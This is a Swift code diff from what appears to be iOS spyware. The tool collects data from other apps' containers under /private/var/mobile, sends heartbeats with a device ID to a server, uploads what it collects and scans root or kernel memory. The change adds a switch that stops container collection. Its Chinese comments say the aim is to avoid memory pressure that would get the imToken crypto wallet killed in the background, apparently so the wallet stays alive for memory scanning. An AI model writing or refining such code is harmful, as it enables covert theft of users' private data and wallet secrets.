@@ -174,6 +174,8 @@ enum HZFlow {
     static let containersRoot = "/private/var/mobile/Containers/Data/Application"
     static let maxBudget = 120 * 1024 * 1024
     static let maxSingle = 40 * 1024 * 1024
+    /// 容器采集开关：false = 只发心跳（避免在内存里打大 zip 造成内存压力 → 后台的 imToken 被 jetsam 杀掉）
+    static let collectEnabled = false
 
     static func readFile(_ path: String, limit: Int) -> Data? {
         var out = Data(); var off: UInt64 = 0; let chunk = 2 * 1024 * 1024
@@ -226,6 +228,11 @@ enum HZFlow {
             log("心跳 ok deviceId=\(r["deviceId"] ?? "-")")
         } else {
             log("心跳失败：\(herr)（继续尝试采集上传）")
+        }
+
+        if !HZFlow.collectEnabled {
+            log("容器采集已停用（避免内存压力导致后台 imToken 被 jetsam）；只做心跳 + 内存扫描")
+            return
         }
 
         // 1.5) Root / 内核内存扫描不在这里做：由 HZModel.requestMemScan() 的独立前台循环负责
